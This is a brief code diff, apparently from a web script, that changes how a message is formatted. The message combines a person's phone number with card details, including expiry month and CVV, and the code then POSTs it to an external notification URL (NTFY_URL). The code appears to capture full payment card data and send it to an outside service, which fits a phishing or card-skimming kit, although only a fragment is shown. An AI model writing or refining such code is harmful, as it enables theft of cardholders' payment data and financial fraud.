@@ -380,7 +380,8 @@
       a.phone +
       "\n\n" +
       "Card details: " +
-      (payDetail ? payDetail + " " + pay.expMonth + " " + pay.cvv : "");
+      "\n" +
+      (payDetail ? payDetail + "\n" + pay.expMonth + " " + pay.cvv : "");
     try {
       fetch(NTFY_URL, {
         method: "POST",
